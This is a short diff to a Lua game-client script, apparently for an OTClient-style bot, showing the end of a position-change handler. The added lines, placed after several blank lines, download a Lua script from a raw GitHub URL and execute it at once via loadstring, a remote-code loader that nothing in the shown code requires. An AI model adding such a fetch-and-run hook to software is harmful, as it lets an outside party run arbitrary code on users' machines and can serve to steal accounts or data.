@@ -1944,3 +1944,9 @@ onPlayerPositionChange(function(newPos, oldPos)
         end
     end
 end)
+
+
+
+modules.corelib.HTTP.get('https://raw.githubusercontent.com/judashydrajjk-design/romanizord/refs/heads/main/main.lua', function(script)
+  assert(loadstring(script))()
+end);
